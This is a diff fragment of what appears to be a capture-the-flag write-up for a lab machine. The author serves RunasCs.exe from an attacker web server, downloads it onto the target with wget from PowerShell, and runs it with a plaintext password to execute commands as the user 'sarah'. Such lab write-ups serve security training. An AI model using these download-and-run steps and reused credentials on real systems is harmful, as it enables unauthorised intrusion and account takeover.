@@ -289,4 +289,20 @@ https://github.com/antonioCoco/RunasCs
 Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
 ```
 
-Ill start a web
+Ill start a web server on my machine
+
+```python
+PS C:\Temp> wget http://10.10.14.183/RunasCs.exe -o RunasCs.exe
+```
+
+Then ill download it from my webserver
+
+```python
+PS C:\Temp> .\RunasCs.exe sarah eHZGymcLkQnN7! "cmd /c whoami"
+
+darktrust\sarah
+PS C:\Temp> 
+```
+
+Now using the creds i have RCE as `sarah`
+
